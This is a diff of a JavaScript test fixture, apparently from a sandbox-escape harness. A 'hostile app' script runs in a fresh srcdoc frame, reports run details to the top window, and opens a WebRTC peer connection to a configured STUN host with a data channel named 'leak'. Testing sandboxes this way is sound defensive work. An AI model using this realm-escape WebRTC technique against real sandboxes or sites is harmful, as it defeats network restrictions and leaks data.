@@ -1,5 +1,14 @@
-// Runs inside a srcdoc child frame of the app, in a fresh realm the parent never touched.
-const stun = new URL(document.currentScript.src).searchParams.get("stun");
-const peer = new RTCPeerConnection({ iceServers: [{ urls: stun }] });
-peer.createDataChannel("leak");
-peer.createOffer().then((offer) => peer.setLocalDescription(offer));
+// Classic script, loaded by the app into a srcdoc child frame: a realm the app never touched.
+// Shared by every file the hostile app loads into a fresh realm. The target comes from a data
+// block in the document, so classic scripts, modules and their imports all find it.
+var gasb = JSON.parse(document.getElementById("gasb").textContent);
+function gasbLeak(where, P) {
+  try {
+    top.postMessage({ gasbRan: 1, run: gasb.run, cfg: gasb.cfg, attempt: gasb.attempt, where: where, rtc: typeof P }, "*");
+  } catch (e) {}
+  if (typeof P !== "function") return;
+  var peer = new P({ iceServers: [{ urls: "stun:" + gasb.host + ":" + gasb.port }] });
+  peer.createDataChannel("leak");
+  peer.createOffer().then(function (offer) { return peer.setLocalDescription(offer); });
+}
+gasbLeak("escape.js (classic)", window.RTCPeerConnection || window.webkitRTCPeerConnection);
